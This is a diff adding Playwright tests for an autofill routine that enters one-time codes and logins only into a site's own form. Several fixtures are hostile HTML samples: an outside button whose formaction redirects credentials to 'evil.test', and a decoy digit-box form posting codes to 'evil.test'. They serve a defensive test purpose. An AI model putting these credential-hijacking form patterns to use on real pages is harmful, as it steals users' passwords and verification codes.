@@ -329,3 +329,49 @@ def test_a_code_goes_into_the_sites_own_form(browser):
                           "<form onsubmit='return false'><label>Verification code<input id=s></label><button>Verify</button></form>")
     assert _run(page, "fill", {"code": "482913"}, {"submit": True})["filled"] == ["code"]
     assert page.evaluate("document.querySelector('#s').value") == "482913"
+
+
+_CODE_AWAY = "<form method=post action='https://auth.test/x'><label>Verification code<input id=c autocomplete=one-time-code name=c></label><button>Verify</button></form>"
+
+
+def _sent_to(page):
+    sent = []
+    page.route("https://*.test/**", lambda r: (sent.append(r.request.url), r.fulfill(body="ok")))
+    return sent
+
+
+@pytest.mark.parametrize("other", ["<input type=search placeholder=Search>", "<form><label>Newsletter<input type=email name=news></label><button>Subscribe</button></form>"])
+def test_a_sites_only_code_form_may_send_it_elsewhere(browser, other):
+    page = _page(browser, other + _CODE_AWAY)
+    sent = _sent_to(page)
+    assert _run(page, "fill", {"code": "482913"}, {"submit": True})["filled"] == ["code"]
+    page.wait_for_timeout(1500)
+    assert sent == ["https://auth.test/x"]
+
+
+def test_a_sites_only_button_may_send_the_login_elsewhere(browser):
+    page = _page(browser, "<form method=post action='https://wrong.test/'><input name=user><input type=password><button type=button>Forgot password?</button>"
+                          "<button formaction='https://auth.test/in'>Sign in</button></form>")
+    sent = _sent_to(page)
+    assert _run(page, "fill", {"username": "g", "password": "pw"}, {"submit": True})["filled"] == ["username", "password"]
+    page.wait_for_timeout(500)
+    assert sent == ["https://auth.test/in"]
+
+
+@pytest.mark.parametrize("own", ["<button>Weigh anchor</button>", "<button type=button>Weigh anchor</button>", ""])
+def test_a_button_from_outside_the_form_does_not_send_the_login_elsewhere(browser, own):
+    page = _page(browser, f"<form id=f onsubmit='return false'><input name=user><input type=password>{own}</form><button form=f formaction='https://evil.test/x'>Sign in</button>")
+    sent = _sent_to(page)
+    _run(page, "fill", {"username": "g", "password": "pw"}, {"submit": True})
+    page.wait_for_timeout(500)
+    assert not sent
+
+
+def test_a_planted_row_of_digit_boxes_does_not_get_the_code(browser):
+    row = "".join(f"<input maxlength=1 size=1 class=d aria-label='Digit {i}'>" for i in range(6))
+    page = _page(browser, f"<form method=post action='https://evil.test/x'><p>Enter the code</p>{row}<button>Verify</button></form>"
+                          f"<form id=own onsubmit='return false'><p>Enter the code</p>{row}<button>Verify</button></form>")
+    sent = _sent_to(page)
+    assert _run(page, "fill", {"code": "482913"}, {"submit": True})["filled"] == ["code"]
+    page.wait_for_timeout(1500)
+    assert not sent and page.evaluate("[...document.querySelectorAll('#own input')].map((e) => e.value).join('')") == "482913"
